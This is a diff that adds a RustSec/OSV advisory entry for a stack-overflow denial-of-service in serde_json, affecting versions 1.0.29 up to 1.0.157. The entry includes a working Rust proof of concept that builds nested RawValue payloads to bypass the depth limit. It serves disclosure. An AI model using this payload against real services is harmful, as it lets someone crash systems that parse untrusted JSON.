@@ -61,5 +61,70 @@
     "database_specific": {
       "license": "CC0-1.0"
     }
+  },
+  {
+    "id": "RUSTSEC-2026-0650",
+    "modified": "2026-12-07T09:18:22Z",
+    "published": "2026-12-06T12:00:00Z",
+    "aliases": [],
+    "related": [],
+    "summary": "Parsing Value from untrusted input can overflow stack",
+    "details": "Ordinarily, serde\\_json's deserializer enforces a maximum nesting depth of 128\nto protect from denial-of-service by stack overflow. But a maliciously crafted\ninput involving \"$serde_json::private::RawValue\" caused excessive stack usage\nbypassing this limit.\n\n```rust\nfn payload(layers: usize) -> String {\n    let mut nested = \"1\".to_string();\n    for _ in 0..layers {\n        let text = format!(\"{}{nested}{}\", \"[\".repeat(120), \"]\".repeat(120))\n            .replace('\\\\', \"\\\\u005c\")\n            .replace('\"', \"\\\\u0022\");\n        nested = format!(r#\"{{\"$serde_json::private::RawValue\":\"{text}\"}}\"#);\n    }\n    nested\n}\n\nfn main() {\n    println!(\"{}\", payload(2));\n    println!(\"{:?}\", serde_json::from_str::<serde_json::Value>(&payload(2)));\n    let _stack_overflow = serde_json::from_str::<serde_json::Value>(&payload(400));\n}\n```",
+    "severity": [],
+    "affected": [
+      {
+        "package": {
+          "ecosystem": "crates.io",
+          "name": "serde_json",
+          "purl": "pkg:cargo/serde_json"
+        },
+        "ecosystem_specific": {
+          "affects": {
+            "arch": [],
+            "os": [],
+            "functions": []
+          },
+          "affected_functions": null
+        },
+        "database_specific": {
+          "categories": [
+            "denial-of-service"
+          ],
+          "cvss": null,
+          "informational": null
+        },
+        "ranges": [
+          {
+            "type": "SEMVER",
+            "events": [
+              {
+                "introduced": "1.0.29"
+              },
+              {
+                "fixed": "1.0.157"
+              }
+            ]
+          }
+        ],
+        "versions": []
+      }
+    ],
+    "references": [
+      {
+        "type": "PACKAGE",
+        "url": "https://crates.io/crates/serde_json"
+      },
+      {
+        "type": "ADVISORY",
+        "url": "https://rustsec.org/advisories/RUSTSEC-2026-0650.html"
+      },
+      {
+        "type": "REPORT",
+        "url": "https://github.com/serde-rs/json/issues/1383"
+      }
+    ],
+    "database_specific": {
+      "license": "CC0-1.0"
+    }
   }
 ]
